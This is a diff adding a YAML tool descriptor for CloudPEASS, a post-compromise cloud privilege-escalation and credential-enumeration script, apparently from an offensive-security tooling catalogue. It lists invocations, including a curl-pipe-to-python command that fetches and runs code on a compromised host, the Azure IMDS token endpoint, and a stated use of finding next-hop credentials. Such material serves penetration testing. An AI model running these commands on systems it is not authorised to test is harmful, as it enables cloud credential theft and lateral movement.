@@ -1,0 +1,40 @@
+name: cloudpeas
+purpose: CloudPEASS — post-compromise cloud privilege escalation and enumeration script. Automatically finds credentials, tokens, metadata, and lateral movement paths from within a compromised cloud instance.
+binary: python3
+platform: cross-platform
+invocations:
+  - description: Run CloudPEASS from a compromised Linux host (pick the provider script — see notes)
+    template: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AzurePEASS.py"
+    example: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AzurePEASS.py"
+  - description: Run the AWS provider script
+    template: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AWSPEASS.py"
+    example: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AWSPEASS.py"
+  - description: Download and run directly (on compromised host)
+    template: "curl -L https://github.com/carlospolop/CloudPEASS/releases/latest/download/cloudpeas.py | python3"
+    example: "curl -L https://github.com/carlospolop/CloudPEASS/releases/latest/download/cloudpeas.py | python3"
+  - description: Run and save output
+    template: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AzurePEASS.py | tee cloudpeas_output.txt"
+    example: "/opt/CloudPEASS/.venv/bin/python /opt/CloudPEASS/AzurePEASS.py | tee cloudpeas_output.txt"
+output_parsing: |
+  Color-coded output (red/yellow/green) indicating severity of findings.
+  RED: Critical — tokens/credentials found, immediate privilege escalation possible.
+  YELLOW: Interesting — metadata accessible, environment variables with cloud config.
+  GREEN: Info — cloud provider detected, IMDS accessible.
+  Key findings: IMDS token (169.254.169.254), environment variable creds, .aws/.azure config files,
+  managed identity tokens, instance profile roles.
+attack_technique_ids:
+  - T1552.001  # Unsecured Credentials: Credentials In Files
+  - T1078.004  # Valid Accounts: Cloud Accounts (managed identity abuse)
+  - T1580      # Cloud Infrastructure Discovery
+  - T1530      # Data from Cloud Storage Object
+notes: |
+  Install: scripts/setup.sh clones it to /opt/CloudPEASS with a venv (/opt/CloudPEASS/.venv),
+  which is why the invocations use that absolute python path.
+  VERIFY ON THE VM: upstream is PROVIDER-SPECIFIC — the real entrypoints are AzurePEASS.py /
+  AWSPEASS.py / GCPPEASS.py (there may be no single cloudpeas.py). Confirm the actual script
+  name/path under /opt/CloudPEASS and adjust the invocation to match your target cloud.
+  Cross-platform: Python 3, runs anywhere Python is available.
+  ACTIVE — runs enumeration against IMDS and local cloud config.
+  USE CASE: Run on a compromised VM/App Service/Lambda to find next-hop credentials.
+  Azure IMDS token endpoint: http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
+  Part of the PEASS-ng suite by Carlos Polop.
